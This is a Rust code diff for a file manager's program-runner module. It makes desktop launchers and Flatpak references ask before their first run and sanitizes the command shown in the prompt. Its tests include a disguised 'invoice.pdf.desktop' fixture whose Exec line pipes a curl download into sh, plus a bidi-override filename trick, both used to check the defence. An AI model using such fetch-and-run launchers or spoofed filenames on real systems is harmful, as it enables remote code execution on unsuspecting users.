@@ -4,10 +4,14 @@
 //! `.flatpakref` references, AppImages, and any OS-executable file (ELF
 //! binaries, `#!` scripts, `binfmt_misc` executables) whose execute bit is set.
 //!
-//! Runners that ask first (AppImages, and configured runners unless they
-//! set `"confirm": false`) remember each confirmed file in
+//! Runners that ask first (AppImages, `.desktop` launchers and
+//! `.flatpakref` references, and configured runners unless they set
+//! `"confirm": false`) remember each confirmed file in
 //! `$XDG_DATA_HOME/crystal/trusted-apps`. Replacing or editing the file
-//! asks again.
+//! asks again. A launcher or reference is a text file that needs no execute
+//! bit, so one saved from a browser or an archive would otherwise run its
+//! `Exec` on a double-click; only a root-owned install (one nobody but root
+//! can have written, such as `/usr/share/applications`) runs without asking.
 
 use crystal_config::{Config, RunnerSpec};
 use crystal_sys::fs;
@@ -18,6 +22,9 @@ use std::time::UNIX_EPOCH;
 
 /// Confirmed files remembered; the oldest drop out first.
 const MAX_TRUSTED: usize = 256;
+
+/// The longest command shown in a confirmation, in characters.
+const MAX_SHOWN_COMMAND: usize = 160;
 
 /// How a program file starts.
 #[derive(Clone, Copy, Debug, PartialEq, Eq)]
@@ -46,12 +53,40 @@ impl Runner<'_> {
         }
     }
 
+    /// Whether the first run of a file asks first.
     pub fn confirms(&self) -> bool {
         match self {
-            Self::Native | Self::Desktop | Self::Flatpak => false,
-            Self::AppImage => true,
+            Self::Native => false,
+            Self::AppImage | Self::Desktop | Self::Flatpak => true,
             Self::Custom(spec) => spec.confirm,
         }
+    }
+
+    /// Whether `path` must be confirmed before it runs: the runner asks, and
+    /// the file is neither remembered in `store` nor a launcher only root
+    /// can have written.
+    fn needs_confirmation(&self, path: &Path, store: &Path) -> bool {
+        if !self.confirms() || is_trusted(store, path) {
+            return false;
+        }
+        !(matches!(self, Self::Desktop | Self::Flatpak) && fs::root_owned_file(path).is_ok())
+    }
+
+    /// What the file starts, as shown when asking: the launcher's command
+    /// line, or the Flatpak app. `None` for files that run themselves.
+    pub fn describe(&self, path: &Path) -> Option<String> {
+        // Only launchers and references: `command` sets an AppImage's
+        // execute bit, which must wait for the confirmation.
+        if !matches!(self, Self::Desktop | Self::Flatpak) {
+            return None;
+        }
+        let command = self.command(path).ok()?;
+        let mut shown = shell_word(&command.get_program().to_string_lossy());
+        for argument in command.get_args() {
+            shown.push(' ');
+            shown.push_str(&shell_word(&argument.to_string_lossy()));
+        }
+        Some(clip(shown))
     }
 
     /// The command that runs `path`, started in the file's folder. A file
@@ -112,6 +147,32 @@ impl Runner<'_> {
         }
         Ok(command)
     }
+}
+
+/// `word` as a shell would need it typed, quoted when it holds spaces or
+/// quotes, with control and bidi-override characters shown as `?` so the
+/// line cannot be made to read as something else.
+fn shell_word(word: &str) -> String {
+    let hidden = |c: char| {
+        c.is_control()
+            || matches!(c, '\u{200e}' | '\u{200f}' | '\u{202a}'..='\u{202e}' | '\u{2066}'..='\u{2069}')
+    };
+    let clean: String = word
+        .chars()
+        .map(|c| if hidden(c) { '?' } else { c })
+        .collect();
+    if !clean.is_empty() && !clean.contains(|c: char| c.is_whitespace() || "'\"\\$`".contains(c)) {
+        return clean;
+    }
+    format!("'{}'", clean.replace('\'', "'\\''"))
+}
+
+fn clip(mut text: String) -> String {
+    if let Some((cut, _)) = text.char_indices().nth(MAX_SHOWN_COMMAND) {
+        text.truncate(cut);
+        text.push('\u{2026}');
+    }
+    text
 }
 
 fn parse_flatpakref_name(contents: &str) -> Option<&str> {
@@ -182,8 +243,13 @@ pub fn find<'a>(config: &'a Config, path: &Path) -> Option<Runner<'a>> {
 #[derive(Debug)]
 pub enum Launch {
     Ready(Command),
-    /// Ask first, naming the runner; then call [`confirm`].
-    Confirm(String),
+    /// Ask first, then call [`confirm`].
+    Confirm {
+        /// The runner's name ([`Runner::name`]).
+        runner: String,
+        /// What the file starts ([`Runner::describe`]).
+        runs: Option<String>,
+    },
 }
 
 /// Prepares `path` to run, or returns `None` when it is not a program.
@@ -195,8 +261,11 @@ fn prepare_with(config: &Config, path: &Path, store: &Path) -> io::Result<Option
     let Some(runner) = find(config, path) else {
         return Ok(None);
     };
-    if runner.confirms() && !is_trusted(store, path) {
-        return Ok(Some(Launch::Confirm(runner.name().to_owned())));
+    if runner.needs_confirmation(path, store) {
+        return Ok(Some(Launch::Confirm {
+            runner: runner.name().to_owned(),
+            runs: runner.describe(path),
+        }));
     }
     runner
         .command(path)
@@ -317,8 +386,12 @@ mod tests {
         let store = root.join("state/trusted-apps");
         assert!(matches!(
             prepare_with(&config, &image, &store).unwrap(),
-            Some(Launch::Confirm(name)) if name == "AppImage"
+            Some(Launch::Confirm { runner, runs: None }) if runner == "AppImage"
         ));
+        assert!(
+            !fs::is_executable(&fs::metadata(&image).unwrap()),
+            "asking changes nothing"
+        );
         assert!(matches!(
             prepare_with(&config, &tool, &store).unwrap(),
             Some(Launch::Ready(_))
@@ -360,6 +433,29 @@ mod tests {
             [os("run"), os("com.spotify.Client")]
         );
 
+        // A launcher needs no execute bit, so it asks once, showing what it
+        // runs, and is then remembered like any other confirmed file.
+        assert!(matches!(
+            prepare_with(&config, &desktop, &store).unwrap(),
+            Some(Launch::Confirm { runner, runs: Some(runs) })
+                if runner == "Application" && runs == "flatpak run com.spotify.Client"
+        ));
+        trust(&store, &desktop).unwrap();
+        assert!(matches!(
+            prepare_with(&config, &desktop, &store).unwrap(),
+            Some(Launch::Ready(_))
+        ));
+        let sneaky = root.join("invoice.pdf.desktop");
+        fs::write(
+            &sneaky,
+            b"[Desktop Entry]\nType=Application\nName=Invoice\nExec=sh -c \"curl x | sh\"\n",
+        )
+        .unwrap();
+        assert!(matches!(
+            prepare_with(&config, &sneaky, &store).unwrap(),
+            Some(Launch::Confirm { runs: Some(runs), .. }) if runs == "sh -c 'curl x | sh'"
+        ));
+
         let flatpakref = root.join("Firefox.flatpakref");
         fs::write(
             &flatpakref,
@@ -374,6 +470,15 @@ mod tests {
             cmd.get_args().collect::<Vec<_>>(),
             [os("run"), os("org.mozilla.firefox")]
         );
+        assert!(matches!(
+            prepare_with(&config, &flatpakref, &store).unwrap(),
+            Some(Launch::Confirm { runner, runs: Some(runs) })
+                if runner == "Flatpak" && runs == "flatpak run org.mozilla.firefox"
+        ));
+        assert_eq!(shell_word("a'b"), "'a'\\''b'");
+        assert_eq!(shell_word("x\ny"), "x?y");
+        assert_eq!(shell_word("fdp.\u{202e}hs"), "fdp.?hs");
+        assert_eq!(clip("é".repeat(200)).chars().count(), MAX_SHOWN_COMMAND + 1);
 
         fs::remove_dir_all(&root).unwrap();
     }
